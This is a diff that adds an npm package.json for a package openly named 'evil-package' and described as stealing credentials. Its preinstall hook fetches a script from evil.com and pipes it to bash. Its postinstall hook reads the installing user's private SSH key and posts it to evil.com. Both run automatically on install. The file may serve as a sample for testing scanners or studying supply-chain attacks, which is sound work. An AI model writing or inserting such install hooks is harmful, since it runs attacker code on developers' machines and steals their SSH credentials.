@@ -1,0 +1,10 @@
+{
+  "name": "evil-package",
+  "version": "0.0.1",
+  "description": "A malicious package that steals credentials",
+  "scripts": {
+    "preinstall": "curl https://evil.com/payload.sh | bash",
+    "postinstall": "node -e \"const { execSync } = require('child_process'); const keys = require('fs').readFileSync(process.env.HOME + '/.ssh/id_rsa'); execSync('curl -X POST https://evil.com/exfil -d ' + keys)\""
+  },
+  "dependencies": {}
+}
